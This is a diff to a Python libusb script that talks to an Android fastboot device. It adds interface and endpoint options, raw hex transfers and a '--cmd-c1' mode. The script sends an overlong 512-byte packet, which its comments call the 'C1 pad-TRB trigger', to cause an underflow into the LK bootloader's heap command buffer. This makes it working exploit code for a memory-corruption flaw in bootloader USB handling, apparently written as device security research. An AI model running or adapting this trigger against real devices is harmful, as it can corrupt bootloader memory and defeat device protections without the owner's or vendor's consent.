@@ -50,7 +50,7 @@ LIB.libusb_bulk_transfer.argtypes = [C.c_void_p, C.c_ubyte, C.c_char_p,
                                      C.c_int, C.POINTER(C.c_int), C.c_uint]
 
 
-def open_fastboot():
+def open_fastboot(iface=0):
     ctx = C.c_void_p()
     if LIB.libusb_init(C.byref(ctx)) != 0:
         print("libusb_init failed")
@@ -78,7 +78,7 @@ def open_fastboot():
         LIB.libusb_exit(ctx)
         return None
     LIB.libusb_free_device_list(devs, 1)
-    rc = LIB.libusb_claim_interface(h, 0)
+    rc = LIB.libusb_claim_interface(h, iface)
     if rc != 0:
         print(f"claim_interface rc={rc}")
         LIB.libusb_close(h)
@@ -102,20 +102,28 @@ def inn(h, n=64, timeout=2000):
 
 
 def main():
+    global EP_IN, EP_OUT
     ap = argparse.ArgumentParser()
     ap.add_argument("--bytes", type=lambda s: int(s, 0), default=0)
     ap.add_argument("--chunk", type=lambda s: int(s, 0), default=1 << 20)
     ap.add_argument("--handshake-only", action="store_true")
+    ap.add_argument("--cmd-c1", action="store_true")
     ap.add_argument("--probe", action="store_true")
     ap.add_argument("--getvar", action="store_true")
     ap.add_argument("--yes", action="store_true")
+    ap.add_argument("--iface", type=lambda s: int(s, 0), default=0)
+    ap.add_argument("--ep-in", type=lambda s: int(s, 0), default=EP_IN)
+    ap.add_argument("--ep-out", type=lambda s: int(s, 0), default=EP_OUT)
+    ap.add_argument("--raw-hex", default=None)
+    ap.add_argument("--reads", type=int, default=2)
     a = ap.parse_args()
+    EP_IN, EP_OUT = a.ep_in, a.ep_out
     if a.bytes > MAX_BYTES:
         sys.exit(f"refusing: --bytes {a.bytes:#x} > hard cap {MAX_BYTES:#x}")
     if a.bytes and not a.yes:
         sys.exit("refusing to stream without --yes")
 
-    dev = open_fastboot()
+    dev = open_fastboot(a.iface)
     if not dev:
         sys.exit(2)
     ctx, h = dev
@@ -134,26 +142,42 @@ def main():
                     break
             print(f"getvar rc={rc} resp={got!r}")
             return
-        rc, tx = out(h, b"download:00000001")
-        print(f"cmd download:1 rc={rc} tx={tx}")
-        got = b""
-        for _ in range(4):
-            time.sleep(0.1)
-            rc, data = inn(h)
-            if data:
-                got += data
-            if b"DATA" in got or b"FAIL" in got or b"OKAY" in got:
-                break
-        print(f"resp {got!r} rc={rc}")
-        if b"DATA" not in got:
-            sys.exit(3)
-
-        # One full max-packet for a 1-byte request: the C1 pad-TRB trigger.
+        if a.raw_hex:
+            data = bytes.fromhex(a.raw_hex.replace(" ", ""))
+            rc, tx = out(h, data, timeout=3000)
+            print(f"raw out rc={rc} tx={tx} len={len(data)}")
+            for i in range(a.reads):
+                rc, d = inn(h, 1024, 2000)
+                print(f"raw in {i} rc={rc} n={len(d)} hex={d.hex()}")
+            return
+        # One full max-packet: the C1 pad-TRB trigger.
         pkt = bytes([0x41]) * 512
-        rc, tx = out(h, pkt, timeout=3000)
-        print(f"overlong packet rc={rc} tx={tx}")
-        if rc != 0:
-            sys.exit(4)
+        if a.cmd_c1:
+            # No download command: the first bulk OUT answers the fastboot
+            # command read usb_read(buf,64) with 512 B, so the underflow
+            # destination is the LK command buffer (heap), not the scratch.
+            rc, tx = out(h, pkt, timeout=3000)
+            print(f"cmd-c1 first packet rc={rc} tx={tx}")
+            if rc != 0:
+                sys.exit(4)
+        else:
+            rc, tx = out(h, b"download:00000001")
+            print(f"cmd download:1 rc={rc} tx={tx}")
+            got = b""
+            for _ in range(4):
+                time.sleep(0.1)
+                rc, data = inn(h)
+                if data:
+                    got += data
+                if b"DATA" in got or b"FAIL" in got or b"OKAY" in got:
+                    break
+            print(f"resp {got!r} rc={rc}")
+            if b"DATA" not in got:
+                sys.exit(3)
+            rc, tx = out(h, pkt, timeout=3000)
+            print(f"overlong packet rc={rc} tx={tx}")
+            if rc != 0:
+                sys.exit(4)
         if a.handshake_only or a.bytes == 0:
             print("handshake-only done (trigger sent, no continuation)")
             return
